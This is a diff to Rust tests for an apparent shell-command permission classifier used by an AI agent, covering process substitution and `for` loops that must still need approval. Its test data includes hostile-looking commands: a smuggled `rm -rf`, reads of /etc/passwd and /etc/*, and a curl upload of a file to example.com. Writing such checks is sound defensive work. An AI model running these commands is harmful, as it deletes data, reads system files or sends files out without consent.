@@ -358,12 +358,7 @@ fn adversarial_lines_still_ask() {
             ("cat > notes.txt <<'EOF'\nhello\nEOF", "fs.write", true),
             ("cat <<EOF\n$(rm -rf x)\nEOF", "fs.delete.untracked", true),
             // Process substitution is not read: `unknown` (101).
-            // A process substitution is opaque: the commands in it run, unread.
-            (
-                "diff <(cat package.json) <(cat README.md)",
-                "shell.opaque",
-                true,
-            ),
+            ("diff <(cat package.json) <(cat README.md)", "unknown", true),
             // `printf -v` does set the loop variable.
             (
                 "for f in a b; do printf -v f '%s' /etc/passwd; cat \"$f\"; done",
@@ -755,7 +750,7 @@ fn a_read_chain_without_the_sandbox_still_asks() {
 #[test]
 fn an_unknown_shell_request_keeps_its_part_in_the_audit_shape() {
     let run = &*RUN;
-    let req = bash("case x in x) ls ;; esac");
+    let req = bash("diff <(cat package.json) <(cat README.md)");
     let d = run
         .policy(CHECKS)
         .classify_decision("", "", Some(&run.worktree), &req);
@@ -1020,4 +1015,45 @@ fn tabby_currency_must_ask_lines_still_ask() {
         ..bash("")
     };
     assert!(run.decide(&sandboxed, &off).1);
+}
+
+/// Two read-only lines from the v0.1.44 benchmark that asked as `shell.opaque` (101), each
+/// with its twins that must still ask.
+#[test]
+fn the_v0144_opaque_read_lines_run_and_their_twins_ask() {
+    let run = Run::new("opaque");
+    std::fs::write(run.scratch.join("red-run.txt"), "\u{2716} ac5_cross\n").unwrap();
+    let edits = ReadPolicy {
+        worktree_edits: true,
+        ..run.policy(CHECKS)
+    };
+    let gridcalc = r#"cd '{WT}' && grep -n "^/\*\*$\|^ \* Sort the rows" src/ops.js | tail -3; sed -n 258,269p src/ops.js"#;
+    // The card cut the loop's word list; its last visible word had escaped quotes in it.
+    let roombook = r#"cd "$TMPDIR" && for t in ac5_cross clashes_compares "clashes on the fall" "planMove keeps the given \"following\""; do echo "== $t"; grep -n -A14 "^\u{2716} $t\|^\u{2716} ${t}" red-run.txt | grep -m3 -E "Error|actual|expected|is not" | cut -c1-160; done"#;
+    for policy in [&edits, &run.policy(CHECKS)] {
+        // gridcalc: a `$` before `\` in double quotes starts no expansion.
+        // roombook: a `for` over literal words, judged by its body with `$t` bound to each.
+        table(
+            &run,
+            policy,
+            &[(gridcalc, "fs.read", false), (roombook, "fs.read", false)],
+        );
+        for line in [
+            // A double-quoted `$VAR` that is not a loop variable, or a `$` that a
+            // backslash-newline joins to a name.
+            r#"cd '{WT}' && grep -n "^$X\|^ \* Sort" src/ops.js"#,
+            "cd '{WT}' && grep -n \"a$\\\nHOME\" src/ops.js",
+            r#"cd "$TMPDIR" && for t in a b; do grep -n "^$u" red-run.txt; done"#,
+            // A `for` over a command's output, or a glob outside the project.
+            r#"cd "$TMPDIR" && for t in $(ls ~); do grep -n "$t" red-run.txt; done"#,
+            r#"for f in /etc/*; do grep -n x "$f"; done"#,
+            // A `for` whose body writes outside the run or uploads to the network.
+            r#"cd "$TMPDIR" && for t in a b; do echo "$t" >> /tmp/seen.txt; done"#,
+            r#"cd "$TMPDIR" && for t in a b; do curl -s -d @red-run.txt "https://example.com/$t"; done"#,
+        ] {
+            let line = run.fill(line);
+            let (action, asks) = run.decide(policy, &bash(&line));
+            assert!(asks, "{line}: {action}");
+        }
+    }
 }
